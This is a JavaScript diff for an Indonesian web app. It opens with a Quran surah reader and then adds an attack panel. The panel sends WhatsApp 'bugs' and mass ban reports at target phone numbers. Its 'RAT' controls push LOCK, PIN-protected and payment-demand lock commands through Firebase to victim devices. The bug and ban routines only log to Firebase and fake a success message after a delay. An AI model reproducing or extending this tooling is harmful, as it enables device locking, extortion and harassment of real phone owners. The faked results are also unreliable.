+            fatihah: { title: "AL - FATIHAH", translate: "Pembukaan (7 Ayat)", ayats: [{ num:1, arab:"بِسْمِ اللَّهِ الرَّحْمَٰنِ الرَّحِيمِ", latin:"Bismillaahirrahmaanirrahiim.", meaning:"Dengan nama Allah Yang Maha Pengasih, Maha Penyayang." },{ num:2, arab:"الْحَمْدُ لِلَّهِ رَبِّ الْعَالَمِينَ", latin:"Alhamdu lillaahi Rabbil 'aalamiin.", meaning:"Segala puji bagi Allah, Tuhan seluruh alam." },{ num:3, arab:"الرَّحْمَٰنِ الرَّحِيمِ", latin:"Ar-Rahmaanir-Rahiim.", meaning:"Yang Maha Pengasih, Maha Penyayang." },{ num:4, arab:"مَالِكِ يَوْمِ الدِّينِ", latin:"Maaliki Yawmid-Diin.", meaning:"Pemilik hari pembalasan." },{ num:5, arab:"إِيَّاكَ نَعْبُدُ وَإِيَّاكَ نَسْتَعِينُ", latin:"Iyyaaka na'budu wa iyyaaka nasta'iin.", meaning:"Hanya kepada Engkaulah kami menyembah dan hanya kepada Engkaulah kami mohon pertolongan." },{ num:6, arab:"اهْدِنَا الصِّرَاطَ الْمُسْتَقِيمَ", latin:"Ihdinas-siraatal-mustaqiim.", meaning:"Tunjukilah kami jalan yang lurus," },{ num:7, arab:"صِرَاطَ الَّذِينَ أَنْعَمْتَ عَلَيْهِمْ غَيْرِ الْمَغْضُوبِ عَلَيْهِمْ وَلَا الضَّالِّينَ", latin:"Siraatalladziina an'amta 'alayhim ghayril-maghduubi 'alayhim waladh-dhaalliin.", meaning:"(yaitu) jalan orang-orang yang telah Engkau beri nikmat; bukan (jalan) mereka yang dimurkai dan bukan (pula) jalan mereka yang sesat." }] },
+            falaq: { title: "AL - FALAQ", translate: "Waktu Subuh (5 Ayat)", ayats: [{ num:1, arab:"قُلْ أَعُوذُ بِرَبِّ الْفَلَقِ", latin:"Qul a'uudzu bi Rabbil-falaq.", meaning:"Katakanlah, 'Aku berlindung kepada Tuhan yang menguasai subuh (fajar),'" },{ num:2, arab:"مِنْ شَرِّ مَا خَلَقَ", latin:"Min syarri maa khalaq.", meaning:"dari kejahatan makhluk yang Dia ciptakan," },{ num:3, arab:"وَمِنْ شَرِّ غَاسِقٍ إِذَا وَقَبَ", latin:"Wa min syarri ghaasiqin idzaa waqab.", meaning:"dan dari kejahatan malam apabila telah gelap gulita," },{ num:4, arab:"وَمِنْ شَرِّ النَّفَّاثَاتِ فِي الْعُقَدِ", latin:"Wa min syarrin-naffaatsaati fil-'uqad.", meaning:"dan dari kejahatan perempuan-perempuan (penyihir) yang meniup pada buhul-buhul (talinya)," },{ num:5, arab:"وَمِنْ شَرِّ حَاسِدٍ إِذَا حَسَدَ", latin:"Wa min syarri haasidin idzaa hasad.", meaning:"dan dari kejahatan orang yang dengki apabila dia dengki.'" }] },
+            nas: { title: "AN - NASS", translate: "Manusia (6 Ayat)", ayats: [{ num:1, arab:"قُلْ أَعُوذُ بِرَبِّ النَّاسِ", latin:"Qul a'uudzu bi Rabbin-naas.", meaning:"Katakanlah, 'Aku berlindung kepada Tuhannya manusia,'" },{ num:2, arab:"مَلِكِ النَّاسِ", latin:"Malikin-naas.", meaning:"Raja manusia," },{ num:3, arab:"إِلَٰهِ النَّاسِ", latin:"Ilaahin-naas.", meaning:"Sembahan manusia," },{ num:4, arab:"مِنْ شَرِّ الْوَسْوَاسِ الْخَنَّاسِ", latin:"Min syarril-waswaasil-khannaas.", meaning:"dari kejahatan (bisikan) setan yang bersembunyi," },{ num:5, arab:"الَّذِي يُوَسْوِسُ فِي صُدُورِ النَّاسِ", latin:"Alladzii yuwaswisu fii suduurin-naas.", meaning:"yang membisikkan (kejahatan) ke dalam dada manusia," },{ num:6, arab:"مِنَ الْجِنَّةِ وَالنَّاسِ", latin:"Minal-jinnati wan-naas.", meaning:"dari (golongan) jin dan manusia.'" }] },
+            dhuha: { title: "AD - DHUHA", translate: "Waktu Duha (11 Ayat)", ayats: [{ num:1, arab:"وَالضُّحَىٰ", latin:"Wad-dhuhaa.", meaning:"Demi waktu duha (ketika matahari naik sepenggalah)," },{ num:2, arab:"وَاللَّيْلِ إِذَا سَجَىٰ", latin:"Wal-layli idzaa sajaa.", meaning:"dan demi malam apabila telah sunyi," },{ num:3, arab:"مَا وَدَّعَكَ رَبُّكَ وَمَا قَلَىٰ", latin:"Maa wadda'aka Rabbuka wa maa qalaa.", meaning:"Tuhanmu tidak meninggalkan engkau (Muhammad) dan tidak (pula) membencimu," },{ num:4, arab:"وَلَلْآخِرَةُ خَيْرٌ لَّكَ مِنَ الْأُولَىٰ", latin:"Wa lal-aakhiratu khayrul laka minal-uulaa.", meaning:"dan sungguh, yang kemudian itu lebih baik bagimu daripada yang permulaan." },{ num:5, arab:"وَلَسَوْفَ يُعْطِيكَ رَبُّكَ فَتَرْضَىٰ", latin:"Wa lasawfa yu'thiika Rabbuka fatardhaa.", meaning:"Dan sungguh, kelak Tuhanmu pasti memberikan karunia-Nya kepadamu, sehingga engkau menjadi puas." },{ num:6, arab:"أَلَمْ يَجِدْكَ يَتِيمًا فَآوَىٰ", latin:"Alam yajidka yatiiman fa aawaa.", meaning:"Bukankah Dia mendapatimu sebagai seorang yatim, lalu Dia melindungi(mu)?" },{ num:7, arab:"وَوَجَدَكَ ضَالًّا فَهَدَىٰ", latin:"Wa wajadka dhaallan fahadaa.", meaning:"Dan Dia mendapatimu sebagai seorang yang bingung, lalu Dia memberikan petunjuk." },{ num:8, arab:"وَوَجَدَكَ عَائِلًا فَأَغْنَىٰ", latin:"Wa wajadka 'aa-ilan fa aghnaa.", meaning:"Dan Dia mendapatimu sebagai seorang yang kekurangan, lalu Dia memberikan kecukupan." },{ num:9, arab:"فَأَمَّا الْيَتِيمَ فَلَا تَقْهَرْ", latin:"Fa ammal-yatiima falaa taqhar.", meaning:"Maka terhadap anak yatim janganlah engkau berlaku sewenang-wenang." },{ num:10, arab:"وَأَمَّا السَّائِلَ فَلَا تَنْهَرْ", latin:"Wa ammas-saa-ila falaa tanhar.", meaning:"Dan terhadap orang yang meminta-minta janganlah engkau menghardik(nya)." },{ num:11, arab:"وَأَمَّا بِنِعْمَةِ رَبِّكَ فَحَدِّثْ", latin:"Wa ammaa bini'mati Rabbika fahaddits.", meaning:"Dan terhadap nikmat Tuhanmu hendaklah engkau nyatakan (dengan bersyukur)." }] },
+            kafirun: { title: "AL - KAFIRUN", translate: "Orang-Orang Kafir (6 Ayat)", ayats: [{ num:1, arab:"قُلْ يَا أَيُّهَا الْكَافِرُونَ", latin:"Qul yaa ayyuhal-kaafiruun.", meaning:"Katakanlah (Muhammad), 'Wahai orang-orang kafir!'" },{ num:2, arab:"لَا أَعْبُدُ مَا تَعْبُدُونَ", latin:"Laa a'budu maa ta'buduun.", meaning:"Aku tidak akan menyembah apa yang kamu sembah," },{ num:3, arab:"وَلَا أَنْتُمْ عَابِدُونَ مَا أَعْبُدُ", latin:"Wa laa antum 'aabiduuna maa a'bud.", meaning:"dan kamu bukan penyembah apa yang aku sembah," },{ num:4, arab:"وَلَا أَنَا عَابِدٌ مَّا عَبَدتُّمْ", latin:"Wa laa ana 'aabidum maa 'abadttum.", meaning:"dan aku tidak pernah menjadi penyembah apa yang kamu sembah," },{ num:5, arab:"وَلَا أَنْتُمْ عَابِدُونَ مَا أَعْبُدُ", latin:"Wa laa antum 'aabiduuna maa a'bud.", meaning:"dan kamu tidak pernah (pula) menjadi penyembah apa yang aku sembah." },{ num:6, arab:"لَكُمْ دِينُكُمْ وَلِيَ دِينِ", latin:"Lakum diinukum wa liya diin.", meaning:"Untukmu agamamu, dan untukku agamaku.'" }] },
+            ikhlas: { title: "AL - IKHLAS", translate: "Ikhlas (4 Ayat)", ayats: [{ num:1, arab:"قُلْ هُوَ اللَّهُ أَحَدٌ", latin:"Qul huwallahu ahad.", meaning:"Katakanlah: Dialah Allah, Yang Maha Esa." },{ num:2, arab:"اللَّهُ الصَّمَدُ", latin:"Allahus-samad.", meaning:"Allah adalah Tuhan yang bergantung kepada-Nya segala sesuatu." },{ num:3, arab:"لَمْ يَلِدْ وَلَمْ يُولَدْ", latin:"Lam yalid wa lam yulad.", meaning:"Dia tidak beranak dan tidak diperanakkan," },{ num:4, arab:"وَلَمْ يَكُن لَّهُ كُفُوًا أَحَدٌ", latin:"Wa lam yakul-lahu kufuwan ahad.", meaning:"dan tidak ada seorang pun yang setara dengan Dia." }] },
+            asr: { title: "AL - ASR", translate: "Waktu Sore (3 Ayat)", ayats: [{ num:1, arab:"وَالْعَصْرِ", latin:"Wal-'asr.", meaning:"Demi masa." },{ num:2, arab:"إِنَّ الْإِنسَانَ لَفِي خُسْرٍ", latin:"Innal-insana lafi khusr.", meaning:"Sungguh, manusia berada dalam kerugian," },{ num:3, arab:"إِلَّا الَّذِينَ آمَنُوا وَعَمِلُوا الصَّالِحَاتِ وَتَوَاصَوْا بِالْحَقِّ وَتَوَاصَوْا بِالصَّبْرِ", latin:"Illalladzina amanu wa 'amilus-shalihati wa tawashaw bil-haqqi wa tawashaw bis-sabr.", meaning:"kecuali orang-orang yang beriman dan mengerjakan kebajikan serta saling menasihati untuk kebenaran dan saling menasihati untuk kesabaran." }] },
+            maun: { title: "AL - MA'UN", translate: "Barang yang Berguna (7 Ayat)", ayats: [{ num:1, arab:"أَرَأَيْتَ الَّذِي يُكَذِّبُ بِالدِّينِ", latin:"Ara'aitalladzi yukadzdzibu bid-diin.", meaning:"Tahukah kamu (orang) yang mendustakan agama?" },{ num:2, arab:"فَذَٰلِكَ الَّذِي يَدُعُّ الْيَتِيمَ", latin:"Fadzaalikalladzi yadu''ul-yatiim.", meaning:"Maka itulah orang yang menghardik anak yatim," },{ num:3, arab:"وَلَا يَحُضُّ عَلَىٰ طَعَامِ الْمِسْكِينِ", latin:"Wa laa yahudhdhu 'alaa tha'aamil-miskiin.", meaning:"dan tidak mendorong memberi makan orang miskin." },{ num:4, arab:"فَوَيْلٌ لِّلْمُصَلِّينَ", latin:"Fawailul-lil-mushallin.", meaning:"Maka celakalah orang yang shalat," },{ num:5, arab:"الَّذِينَ هُمْ عَن صَلَاتِهِمْ سَاهُونَ", latin:"Alladziina hum 'an shalaatihim saahuun.", meaning:"(yaitu) orang-orang yang lalai terhadap shalatnya," },{ num:6, arab:"الَّذِينَ هُمْ يُرَاءُونَ", latin:"Alladziina hum yuraa-uun.", meaning:"yang berbuat riya," },{ num:7, arab:"وَيَمْنَعُونَ الْمَاعُونَ", latin:"Wa yamna'uunal-maa'uun.", meaning:"dan enggan memberikan bantuan." }] }
+        };
+
+        function openSurahView(key) {
+            const surah = surahDatabase[key];
+            if(!surah) return;
+            const titleEl = document.getElementById('surahTitleName');
+            const translateEl = document.getElementById('surahTitleTranslate');
+            const ayatBox = document.getElementById('ayatRenderBox');
+            if (titleEl) titleEl.innerText = surah.title;
+            if (translateEl) translateEl.innerText = surah.translate;
+            let html = "";
+            surah.ayats.forEach(ayat => {
+                html += `<div class="ayat-card"><div class="ayat-num">AYAT ${ayat.num}</div><div class="ayat-arabic">${ayat.arab}</div><div class="ayat-latin">${ayat.latin}</div><div class="ayat-meaning">${ayat.meaning}</div></div>`;
+            });
+            if (ayatBox) ayatBox.innerHTML = html;
+            switchView('screenHub', 'screenSurahReader');
+        }
+
+        // ===== SENDER PRIVAT DENGAN LOADING =====
+        window.generatePrivateSender = function() {
+            let num = document.getElementById('privateSenderNum').value.trim();
+            if (!num) { showToast("Masukkan nomor"); return; }
+            if (!num.startsWith("62")) { showToast("Nomor berawalan 62"); return; }
+            
+            // TAMPILKAN LOADING NAGA
+            const modal = document.getElementById('nagaBanModal');
+            const text = document.getElementById('nagaLoadingText');
+            const sub = document.getElementById('nagaSubText');
+            modal.style.display = 'flex';
+            text.innerText = '🐉 MEMBUAT KODE SENDER...';
+            sub.innerText = 'Proses generating token unik';
+            
+            setTimeout(() => {
+                let chars = "ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789", part1 = "", part2 = "";
+                for(let i=0;i<4;i++) { part1+=chars[Math.floor(Math.random()*chars.length)]; part2+=chars[Math.floor(Math.random()*chars.length)]; }
+                savedPrivateToken = `${part1}-${part2}`;
+                if (isPrivateSenderInstalled && isPrivatePublished) { globalSenderRef.transaction((current) => Math.max(0, (current || 0) - 1)); }
+                isPrivateSenderInstalled = true;
+                savedPrivateNum = num;
+                if (isPrivatePublished) { isPrivatePublished = false; localStorage.removeItem('isPrivatePublished'); }
+                localStorage.setItem('isPrivateSenderInstalled', 'true');
+                localStorage.setItem('savedPrivateToken', savedPrivateToken);
+                localStorage.setItem('savedPrivateNum', savedPrivateNum);
+                document.getElementById('tokenResultArea').style.display = 'block';
+                document.getElementById('generatedTokenText').innerText = savedPrivateToken;
+                document.getElementById('pribadiStatusSubtitle').innerText = savedPrivateToken;
+                updatePublicSenderUI();
+                modal.style.display = 'none';
+                showToast("✅ SENDER PRIVAT DIPASANG");
+            }, 2500);
+        };
+
+        window.deletePrivateSender = function() {
+            if(!isPrivateSenderInstalled) { showToast("Belum ada sender"); return; }
+            if (isPrivatePublished) { globalSenderRef.transaction((current) => Math.max(0, (current || 0) - 1)); }
+            isPrivateSenderInstalled = false;
+            savedPrivateToken = "";
+            savedPrivateNum = "";
+            isPrivatePublished = false;
+            localStorage.removeItem('isPrivateSenderInstalled');
+            localStorage.removeItem('savedPrivateToken');
+            localStorage.removeItem('savedPrivateNum');
+            localStorage.removeItem('isPrivatePublished');
+            document.getElementById('privateSenderNum').value = "";
+            document.getElementById('tokenResultArea').style.display = 'none';
+            document.getElementById('pribadiStatusSubtitle').innerText = "x Kosong";
+            updatePublicSenderUI();
+            showToast("SENDER DIHAPUS");
+        };
+
+        function publishPrivateSender() {
+            if (!isPrivateSenderInstalled) { showToast("Tidak ada sender privat!"); return; }
+            if (isPrivatePublished) { showToast("Sudah publik!"); return; }
+            globalSenderRef.transaction((current) => (current || 0) + 1).then(() => {
+                isPrivatePublished = true;
+                localStorage.setItem('isPrivatePublished', 'true');
+                updatePublicSenderUI();
+                showToast(`Sender ${savedPrivateNum} dipublik ke GLOBAL`);
+            }).catch(err => showToast("Gagal publikasi"));
+        }
+
+        function updatePublicSenderUI() {
+            const pubArea = document.getElementById('publicSenderButtonArea');
+            if (!isPrivateSenderInstalled) { pubArea.style.display = 'none'; return; }
+            pubArea.style.display = 'block';
+            if (isPrivatePublished) {
+                document.getElementById('publicSenderBtn').style.display = 'none';
+                document.getElementById('publicStatusText').innerText = 'Sender telah dipublik Ke GLOBAL';
+            } else {
+                document.getElementById('publicSenderBtn').style.display = 'block';
+                document.getElementById('publicStatusText').innerText = '';
+            }
+            updateProfilUI();
+        }
+
+        function loadGlobalSenderCount() {
+            globalSenderRef.on('value', (snapshot) => {
+                globalSenderCount = snapshot.val() || 0;
+                document.getElementById('globalStatusSubtitle').innerText = globalSenderCount + " sender";
+                document.getElementById('onlineBadgeText').innerHTML = `● ${globalSenderCount} sender online`;
+            });
+        }
+
+        // ===== BUG ATTACK =====
+        function toggleSpinnerDropdown() {
+            let list = document.getElementById('spinnerList');
+            let icon = document.getElementById('spinnerIcon');
+            list.classList.toggle('open');
+            icon.className = list.classList.contains('open') ? "fas fa-chevron-up" : "fas fa-chevron-down";
+        }
+
+        function selectBugOption(value) {
+            document.getElementById('selectedBugName').innerText = value;
+            document.getElementById('spinnerList').classList.remove('open');
+            document.getElementById('spinnerIcon').className = "fas fa-chevron-down";
+        }
+
+        function setSenderMethod(type) {
+            selectedSenderMode = type;
+            let p = document.getElementById('senderPribadi'), g = document.getElementById('senderGlobal');
+            if(type==='Pribadi') { p.classList.add('active'); g.classList.remove('active'); }
+            else { g.classList.add('active'); p.classList.remove('active'); }
+        }
+
+        // ===== PROSES BUG DENGAN LOADING NAGA =====
+        async function processBugSubmission() {
+            let target = document.getElementById('targetNumber').value.trim();
+            let bug = document.getElementById('selectedBugName').innerText;
+            if (!target) { showToast("Masukkan nomor target"); return; }
+            if (!target.startsWith("62")) { showToast("Nomor berawalan 62"); return; }
+            if (selectedSenderMode === "Global" && globalSenderCount === 0) { showToast("Sender Global tersedia 0"); return; }
+            if (selectedSenderMode === "Pribadi" && !isPrivateSenderInstalled) { showToast("Pasang sender privat dulu"); return; }
+            
+            // TAMPILKAN LOADING NAGA
+            const modal = document.getElementById('nagaBanModal');
+            const text = document.getElementById('nagaLoadingText');
+            const sub = document.getElementById('nagaSubText');
+            modal.style.display = 'flex';
+            text.innerText = '🔥 MENGIRIM BUG...';
+            sub.innerText = `Target: ${target} | Bug: ${bug}`;
+            
+            setTimeout(async () => {
+                try {
+                    await attacksRef.push({
+                        target: target,
+                        bugType: bug,
+                        senderMode: selectedSenderMode,
+                        senderId: selectedSenderMode === "Pribadi" ? savedPrivateToken : "GLOBAL",
+                        attacker: currentUsername,
+                        timestamp: Date.now(),
+                        status: "SUCCESS"
+                    });
+                } catch(e) { console.warn(e); }
+                modal.style.display = 'none';
+                showToast(`✅ Bug terkirim ke ${target} dengan ${bug}`);
+                document.getElementById('targetNumber').value = '';
+            }, 3000);
+        }
+
+        // ===== BAN / UNBAN =====
+        function startBanProcess() {
+            const target = document.getElementById('banTargetNumber').value.trim();
+            const method = document.getElementById('banMethodSelect').value;
+            if (!target) { showToast("Masukkan nomor target"); return; }
+            if (!target.startsWith("62")) { showToast("Nomor harus diawali 62"); return; }
+            if (!isPrivateSenderInstalled) { showToast("⚠️ Pasang SENDER PRIVAT"); return; }
+            const modal = document.getElementById('nagaBanModal');
+            const text = document.getElementById('nagaLoadingText');
+            const sub = document.getElementById('nagaSubText');
+            modal.style.display = 'flex';
+            text.innerText = `🔥 MENGIRIM ${method.toUpperCase()}...`;
+            sub.innerText = `Target: ${target} | Sender: ${savedPrivateToken}`;
+            setTimeout(() => {
+                attacksRef.push({
+                    type: 'BAN',
+                    target: target,
+                    method: method,
+                    sender: savedPrivateToken,
+                    attacker: currentUsername,
+                    status: 'SUCCESS',
+                    timestamp: Date.now()
+                }).then(() => {
+                    modal.style.display = 'none';
+                    showToast(`✅ BANNED ${target} dengan ${method}`);
+                    document.getElementById('banTargetNumber').value = '';
+                }).catch(() => {
+                    modal.style.display = 'none';
+                    showToast('❌ Gagal mengirim report');
+                });
+            }, 3500);
+        }
+
+        function startUnbanProcess() {
+            const target = document.getElementById('unbanTargetNumber').value.trim();
+            const method = document.getElementById('unbanMethodSelect').value;
+            if (!target) { showToast("Masukkan nomor target"); return; }
+            if (!target.startsWith("62")) { showToast("Nomor harus diawali 62"); return; }
+            if (!isPrivateSenderInstalled) { showToast("⚠️ Pasang SENDER PRIVAT"); return; }
+            const modal = document.getElementById('nagaBanModal');
+            const text = document.getElementById('nagaLoadingText');
+            const sub = document.getElementById('nagaSubText');
+            modal.style.display = 'flex';
+            text.innerText = `🛡️ MEMPROSES UNBAN ${method.toUpperCase()}...`;
+            sub.innerText = `Target: ${target} | Sender: ${savedPrivateToken}`;
+            setTimeout(() => {
+                attacksRef.push({
+                    type: 'UNBAN',
+                    target: target,
+                    method: method,
+                    sender: savedPrivateToken,
+                    attacker: currentUsername,
+                    status: 'SUCCESS',
+                    timestamp: Date.now()
+                }).then(() => {
+                    modal.style.display = 'none';
+                    showToast(`✅ UNBANNED ${target} dengan ${method}`);
+                    document.getElementById('unbanTargetNumber').value = '';
+                }).catch(() => {
+                    modal.style.display = 'none';
+                    showToast('❌ Gagal proses unban');
+                });
+            }, 3500);
+        }
+
+        // ===== DOWNLOADER =====
+        async function downloadYouTube(type) {
+            let link = document.getElementById('youtubeLink').value.trim();
+            if (!link) { showToast("Masukkan link YouTube"); return; }
+            let resultDiv = document.getElementById('youtubeResult');
+            resultDiv.style.display = 'block';
+            resultDiv.innerHTML = '<div class="spinner-loader" style="width:30px;height:30px;"></div> Loading...';
+            try {
+                let api = `https://api.vevioz.com/api/button/${type==='mp3'?'mp3':'video'}/${encodeURIComponent(link)}`;
+                let res = await fetch(api);
+                let data = await res.json();
+                if (data && data.url) {
+                    resultDiv.innerHTML = `<i class="fas ${type==='mp3'?'fa-music':'fa-video'}"></i> ${type==='mp3'?'MP3':'Video'} siap:<br><a href="${data.url}" target="_blank">Lihat</a><br><a href="${data.url}" download class="btn-download" style="display:inline-block; margin-top:10px;">Download ${type==='mp3'?'MP3':'Video'}</a>`;
+                } else { resultDiv.innerHTML = '<span style="color:#ff6666;">Gagal, coba link lain</span>'; }
+            } catch(e) { resultDiv.innerHTML = '<span style="color:#ff6666;">Error: ' + e.message + '</span>'; }
+        }
+
+        async function downloadTikTok(type) {
+            let link = document.getElementById('tiktokLink').value.trim();
+            if (!link) { showToast("Masukkan link TikTok"); return; }
+            let resultDiv = document.getElementById('tiktokResult');
+            resultDiv.style.display = 'block';
+            resultDiv.innerHTML = '<div class="spinner-loader" style="width:30px;height:30px;"></div> Loading...';
+            try {
+                let api = `https://tikwm.com/api/?url=${encodeURIComponent(link)}`;
+                let res = await fetch(api);
+                let data = await res.json();
+                if (data && data.data) {
+                    let videoUrl = data.data.play;
+                    let musicUrl = data.data.music;
+                    if (type === 'video' && videoUrl) {
+                        resultDiv.innerHTML = `<i class="fas fa-video"></i> Video siap:<br><a href="${videoUrl}" target="_blank">Lihat</a><br><a href="${videoUrl}" download class="btn-download" style="display:inline-block; margin-top:10px;">Download Video</a>`;
+                    } else if (type === 'mp3' && musicUrl) {
+                        resultDiv.innerHTML = `<i class="fas fa-music"></i> Audio siap:<br><a href="${musicUrl}" target="_blank">Dengar</a><br><a href="${musicUrl}" download class="btn-download" style="display:inline-block; margin-top:10px;">Download MP3</a>`;
+                    } else { resultDiv.innerHTML = '<span style="color:#ff6666;">Gagal mengambil media</span>'; }
+                } else { resultDiv.innerHTML = '<span style="color:#ff6666;">Gagal, cek link atau coba lagi.</span>'; }
+            } catch(e) { resultDiv.innerHTML = '<span style="color:#ff6666;">Error: ' + e.message + '</span>'; }
+        }
+
+        // ===== PROFIL & DEVICE =====
+        function updateProfilUI() {
+            document.getElementById('profilUsername').innerText = currentUsername || '-';
+            document.getElementById('profilUserId').innerText = '#' + (currentUsername || 'Unknown');
+            document.getElementById('profilRole').innerText = currentUserRole || '-';
+            document.getElementById('profilActiveSenders').innerText = isPrivateSenderInstalled ? 1 : 0;
+        }
+
+        function getRealDeviceName() {
+            let ua = navigator.userAgent;
+            if (ua.includes("SM-S928B")) return "Samsung Galaxy S24 Ultra";
+            if (ua.includes("SM-S918B")) return "Samsung Galaxy S23 Ultra";
+            if (ua.includes("SM-S908B")) return "Samsung Galaxy S22 Ultra";
+            if (ua.includes("iPhone15,2")) return "iPhone 14 Pro";
+            if (ua.includes("iPhone15,3")) return "iPhone 14 Pro Max";
+            if (ua.includes("iPhone16,1")) return "iPhone 15 Pro";
+            if (ua.includes("iPhone16,2")) return "iPhone 15 Pro Max";
+            if (ua.includes("iPhone17,1")) return "iPhone 16 Pro";
+            if (ua.includes("iPhone17,2")) return "iPhone 16 Pro Max";
+            if (ua.includes("Pixel 9")) return "Google Pixel 9";
+            if (ua.includes("Pixel 8")) return "Google Pixel 8";
+            if (ua.includes("Android")) {
+                if (ua.includes("Samsung")) return "Samsung Galaxy";
+                if (ua.includes("Xiaomi")) return "Xiaomi";
+                if (ua.includes("Redmi")) return "Redmi";
+                if (ua.includes("POCO")) return "Poco";
+                if (ua.includes("Oppo")) return "Oppo";
+                if (ua.includes("Realme")) return "Realme";
+                if (ua.includes("vivo")) return "Vivo";
+                if (ua.includes("OnePlus")) return "OnePlus";
+                if (ua.includes("Google")) return "Google Pixel";
+                return "Android Device";
+            }
+            if (ua.includes("Windows")) return "Windows PC";
+            if (ua.includes("Macintosh")) return "MacBook/iMac";
+            if (ua.includes("Linux")) return "Linux Device";
+            return "Unknown Device";
+        }
+
+        function updateDeviceInfo() {
+            document.getElementById('deviceName').innerHTML = `<span style="color:#00ffcc;">${getRealDeviceName()}</span>`;
+            let ua = navigator.userAgent;
+            let androidMatch = ua.match(/Android\s([0-9.]+)/);
+            document.getElementById('androidVersion').innerHTML = androidMatch ? `<span style="color:#00ffcc;">Android ${androidMatch[1]}</span>` : '<span style="color:#ffaa33;">Unknown</span>';
+            let rootIndicators = ['magisk', 'supersu', 'kingroot', 'test-keys', 'userdebug'];
+            let isRoot = rootIndicators.some(ind => ua.toLowerCase().includes(ind));
+            document.getElementById('rootStatus').innerHTML = isRoot ? '<span style="color:#ff6666;"> ROOT TERDETEKSI</span>' : '<span style="color:#00ffcc;"> Tidak Terdeteksi Root</span>';
+            if ('deviceMemory' in navigator) {
+                document.getElementById('ramInfo').innerHTML = `<span style="color:#00ffcc;">${navigator.deviceMemory} GB</span>`;
+            } else {
+                document.getElementById('ramInfo').innerHTML = '<span style="color:#ffaa33;">Tidak tersedia</span>';
+            }
+            if ('getBattery' in navigator) {
+                navigator.getBattery().then(battery => {
+                    let level = Math.round(battery.level * 100);
+                    let levelColor = level <= 20 ? '#ff6666' : (level <= 50 ? '#ffaa33' : '#00ffcc');
+                    document.getElementById('batteryLevel').innerHTML = `<span style="color:${levelColor};">${level}%</span>`;
+                    document.getElementById('chargingStatus').innerHTML = battery.charging ? '<span style="color:#00ffcc;"> Sedang Mengisi</span>' : '<span style="color:#ffaa33;"> Tidak Mengisi</span>';
+                }).catch(() => {
+                    document.getElementById('batteryLevel').innerHTML = '<span style="color:#ffaa33;">Tidak tersedia</span>';
+                    document.getElementById('chargingStatus').innerHTML = '<span style="color:#ffaa33;">Tidak tersedia</span>';
+                });
+            } else {
+                document.getElementById('batteryLevel').innerHTML = '<span style="color:#ffaa33;">Tidak tersedia</span>';
+                document.getElementById('chargingStatus').innerHTML = '<span style="color:#ffaa33;">Tidak tersedia</span>';
+            }
+        }
+
+        // ===== RAT FUNCTIONS =====
+        let ratSelectedBg = "black", ratSelectedBgV2 = "black";
+        function ratShowModal(id) { document.getElementById(id).classList.add('show'); }
+        function ratCloseModal(id) { document.getElementById(id).classList.remove('show'); }
+        function ratShowSuccess(msg) { document.getElementById('ratSuccessMessage').innerText = msg; ratShowModal('ratModalSuccess'); }
+        function ratSelectBg(color, el) { ratSelectedBg = color; document.querySelectorAll('#ratModalLock .rat-bg-option').forEach(btn => btn.classList.remove('active')); el.classList.add('active'); }
+        function ratSelectBgV2(color, el) { ratSelectedBgV2 = color; document.querySelectorAll('#ratModalLockV2 .rat-bg-option').forEach(btn => btn.classList.remove('active')); el.classList.add('active'); }
+        function ratGetTarget() { let t = document.getElementById('ratTargetId').value.trim(); if (!t) { ratShowSuccess("ID Target kosong!"); return null; } return t; }
+        function ratSendCommand(tid, data) { if (tid) db.ref('commands/'+tid).set(data).catch(e=>console.log(e)); ratShowSuccess("Lock terkirim"); }
+        function ratShowLock() { ratSelectedBg="black"; document.querySelectorAll('#ratModalLock .rat-bg-option').forEach(btn=>btn.classList.remove('active')); document.querySelector('#ratModalLock .bg-black').classList.add('active'); ratShowModal('ratModalLock'); }
+        function ratShowUnlock() { ratShowModal('ratModalUnlock'); }
+        function ratShowLockV2() { ratSelectedBgV2="black"; document.querySelectorAll('#ratModalLockV2 .rat-bg-option').forEach(btn=>btn.classList.remove('active')); document.querySelector('#ratModalLockV2 .bg-black').classList.add('active'); ratShowModal('ratModalLockV2'); }
+        function ratShowUnlockV2() { ratShowModal('ratModalUnlockV2'); }
+        function ratShowSOSLock() { ratShowModal('ratModalSOSLock'); }
+        function ratShowSOSUnlock() { ratShowModal('ratModalSOSUnlock'); }
+        function ratShowToast() { ratShowModal('ratModalToast'); }
+        function ratShowSenter() { ratShowModal('ratModalSenter'); }
+        function ratShowReset() { ratShowModal('ratModalReset'); }
+        function ratShowHell() { ratShowModal('ratModalHell'); }
+        function ratSendLock() { let t=ratGetTarget(); if(!t) return; let sender=document.getElementById('ratLockSender').value.trim(); let pin=document.getElementById('ratLockPin').value.trim(); if(!sender||!pin){ ratShowSuccess("Isi nama dan PIN"); return; } let bg = ratSelectedBg==='black'?'#000':(ratSelectedBg==='gray'?'#555':'#f00'); ratSendCommand(t,{status:'LOCK',sender:sender,key:pin,bgColor:ratSelectedBg,bgValue:bg,timestamp:Date.now()}); ratCloseModal('ratModalLock'); }
+        function ratSendUnlock() { let t=ratGetTarget(); if(!t) return; ratSendCommand(t,{status:'UNLOCK',timestamp:Date.now()}); ratCloseModal('ratModalUnlock'); }
+        function ratSendLockV2() { let t=ratGetTarget(); if(!t) return; let p=document.getElementById('ratV2Pengirim').value.trim(); let n=document.getElementById('ratV2NoHp').value.trim(); let nom=document.getElementById('ratV2Nominal').value.trim(); let m=document.getElementById('ratV2Metode').value.trim(); if(!p||!n||!nom){ ratShowSuccess("Isi semua field"); return; } let bg = ratSelectedBgV2==='black'?'#000':(ratSelectedBgV2==='gray'?'#555':'#f00'); ratSendCommand(t,{status:'LOCK_V2',pengirim:p,noHp:n,nominal:nom,metode:m,bgColor:ratSelectedBgV2,bgValue:bg,timestamp:Date.now()}); ratCloseModal('ratModalLockV2'); }
+        function ratSendUnlockV2() { let t=ratGetTarget(); if(!t) return; ratSendCommand(t,{status:'UNLOCK_V2',timestamp:Date.now()}); ratCloseModal('ratModalUnlockV2'); }
+        function ratSendSOSLock() { let t=ratGetTarget(); if(!t) return; let msg=document.getElementById('ratSOSMessage').value.trim(); if(!msg){ ratShowSuccess("Isi pesan SOS"); return; } ratSendCommand(t,{status:'SOS_LOCK',message:msg,timestamp:Date.now()}); ratCloseModal('ratModalSOSLock'); }
+        function ratSendSOSUnlock() { let t=ratGetTarget(); if(!t) return; ratSendCommand(t,{status:'SOS_UNLOCK',timestamp:Date.now()}); ratCloseModal('ratModalSOSUnlock'); }
